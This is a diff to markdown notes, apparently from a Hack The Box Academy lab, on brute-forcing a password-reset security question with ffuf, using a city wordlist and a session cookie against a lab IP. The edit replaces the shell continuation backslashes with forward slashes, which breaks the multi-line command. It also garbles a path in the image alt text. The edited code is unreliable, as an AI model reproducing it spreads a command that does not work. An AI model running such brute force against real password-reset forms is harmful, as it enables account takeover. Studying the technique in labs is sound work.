@@ -1,4 +1,4 @@
----
+﻿---
 icon: key
 ---
 
@@ -65,7 +65,7 @@ To set up our brute-force attack, we first need to specify the user we want to t
 
 As an example, we will target the user `admin`. After specifying the username, we must answer the user's security question. The corresponding request looks like this:
 
-![HTTP request and response. Request: POST to /security\_question.php with response "test". Response: "Incorrect response."](https://academy.hackthebox.com/storage/modules/269/pw/pwreset_3.png)
+![HTTP request and response. Request: POST to /security/_question.php with response "test". Response: "Incorrect response."](https://academy.hackthebox.com/storage/modules/269/pw/pwreset_3.png)
 
 We can set up the corresponding `ffuf` command from this request to brute-force the answer. Keep in mind that we need to specify our session cookie to associate our request with the username `admin` we specified in the previous step:
 
@@ -174,10 +174,10 @@ cat world-cities.csv | grep Germany | cut -d ',' -f1 > german_cities.txt
 
 {% code overflow="wrap" %}
 ```bash
-ffuf -w german_cities.txt -u http://154.57.164.64:31070/security_question.php -X POST \
-     -H "Content-Type: application/x-www-form-urlencoded" \
-     -b "PHPSESSID=br7f5u19vsee3kcs4n8teiq3mo" \
-     -d "security_response=FUZZ" \
+ffuf -w german_cities.txt -u http://154.57.164.64:31070/security_question.php -X POST /
+     -H "Content-Type: application/x-www-form-urlencoded" /
+     -b "PHPSESSID=br7f5u19vsee3kcs4n8teiq3mo" /
+     -d "security_response=FUZZ" /
      -fr "Incorrect response"
 ```
 {% endcode %}
